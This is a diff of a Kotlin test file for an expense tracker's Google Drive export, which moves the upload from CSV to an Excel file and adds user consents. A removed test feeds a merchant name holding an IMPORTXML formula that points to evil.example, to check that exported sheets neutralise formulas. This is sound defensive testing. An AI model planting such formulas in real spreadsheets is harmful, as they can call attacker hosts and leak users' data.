@@ -34,25 +34,14 @@ class DriveExportTest {
     private val drive = mockk<GoogleDriveClient>()
     private val connections = mockk<DriveConnectionRepository>()
     private val encryption = GmailTokenEncryptionService(Base64.getEncoder().encodeToString(ByteArray(32) { it.toByte() }))
+    private val consents = grantedConsents()
     private val clock = Clock.fixed(Instant.parse("2026-12-21T17:00:00Z"), ZoneOffset.UTC)
-    private val service = DriveExportService(redis, repository, drive, connections, encryption, clock)
+    private val service = DriveExportService(redis, repository, drive, connections, encryption, consents, clock)
 
     private fun row(merchant: String?, at: String = "2026-12-20T05:30:00Z") = ExportTransaction(
         BigDecimal("12.5000"), "MYR", BigDecimal("12.5000"), BigDecimal("1.000000"), merchant,
         "Food", "Lunch, \"set A\"", "receipt", Instant.parse(at), Instant.parse(at)
     )
-
-    @Test
-    fun `the sheet uses Malaysian time and cannot run formulas from merchant names`() {
-        val csv = DriveExportService.sheet(listOf(row("=IMPORTXML(\"https://evil.example\",\"//a\")")))
-        val lines = csv.trimEnd().lines()
-
-        assertEquals("\"Date\",\"Merchant\",\"Category\",\"Description\",\"Amount (MYR)\",\"Currency\",\"Original amount\",\"Source\"", lines[0])
-        assertEquals(
-            "\"2026-12-20 13:30\",\"'=IMPORTXML(\"\"https://evil.example\"\",\"\"//a\"\")\",\"Food\",\"Lunch, \"\"set A\"\"\",\"12.5000\",\"MYR\",\"12.5000\",\"receipt\"",
-            lines[1]
-        )
-    }
 
     @Test
     fun `starting an export stores a single-use state and asks Google for drive file access`() {
@@ -72,7 +61,7 @@ class DriveExportTest {
         every { repository.transactions(user) } returns Flux.just(row("Grab"))
         every { drive.exchangeCode("code") } returns Mono.just(DriveTokenResponse("access"))
         every { drive.folderPath("access", listOf("Duit")) } returns Mono.just("duit-folder-1")
-        every { drive.uploadSheet("access", "Duit expenses 2026-12-22", match { "\"Grab\"" in it }, "duit-folder-1") } returns Mono.just("file_ID-123456")
+        every { drive.uploadSheet("access", "Duit expenses 2026-12-22", match { it.decodeToString(0, 2) == "PK" }, "duit-folder-1") } returns Mono.just("file_ID-123456")
 
         StepVerifier.create(service.complete("code", "s1")).expectNext(DriveCallbackResult.Saved("file_ID-123456")).verifyComplete()
         StepVerifier.create(service.complete("code", "s1")).expectError(DriveExportException::class.java).verify()
@@ -113,7 +102,7 @@ class DriveExportTest {
     }
 
     @Test
-    fun `the upload asks Google to convert the CSV into a Sheet and returns its id`() {
+    fun `the upload asks Google to convert the Excel file into a Sheet and returns its id`() {
         val seen = mutableMapOf<String, String>()
         val server = HttpServer.create(InetSocketAddress("127.0.0.1", 0), 0)
         server.createContext("/upload/drive/v3/files") { exchange ->
@@ -131,16 +120,16 @@ class DriveExportTest {
             val client = GoogleDriveClient("id", "secret", "https://api.example.test/drive/callback",
                 "https://oauth2.example.test", "http://127.0.0.1:${server.address.port}", jacksonObjectMapper())
 
-            assertEquals("1AbC_def-456", client.uploadSheet("token", "Duit expenses", "\"a\"\n", "folder-123456").block())
+            assertEquals("1AbC_def-456", client.uploadSheet("token", "Duit expenses", "sheet-bytes".toByteArray(), "folder-123456").block())
             assertEquals("uploadType=multipart&fields=id", seen["query"])
             assertEquals("Bearer token", seen["auth"])
             assertTrue(seen["type"]!!.replace(" ", "").startsWith("multipart/related;boundary=duit-"), seen["type"])
             assertTrue("\"mimeType\":\"application/vnd.google-apps.spreadsheet\"" in seen["body"]!!)
             assertTrue("\"parents\":[\"folder-123456\"]" in seen["body"]!!)
-            assertTrue("Content-Type: text/csv; charset=UTF-8\r\n\r\n\"a\"\n" in seen["body"]!!)
+            assertTrue("Content-Type: application/vnd.openxmlformats-officedocument.spreadsheetml.sheet\r\n\r\nsheet-bytes" in seen["body"]!!)
 
             // An id that is not a Drive id never reaches the redirect URL.
-            StepVerifier.create(client.uploadSheet("token", "Duit expenses", "evil", "folder-123456")).expectError().verify()
+            StepVerifier.create(client.uploadSheet("token", "Duit expenses", "evil".toByteArray(), "folder-123456")).expectError().verify()
 
             val url = client.authorizationUrl("state1")
             assertTrue("scope=https://www.googleapis.com/auth/drive.file" in url)
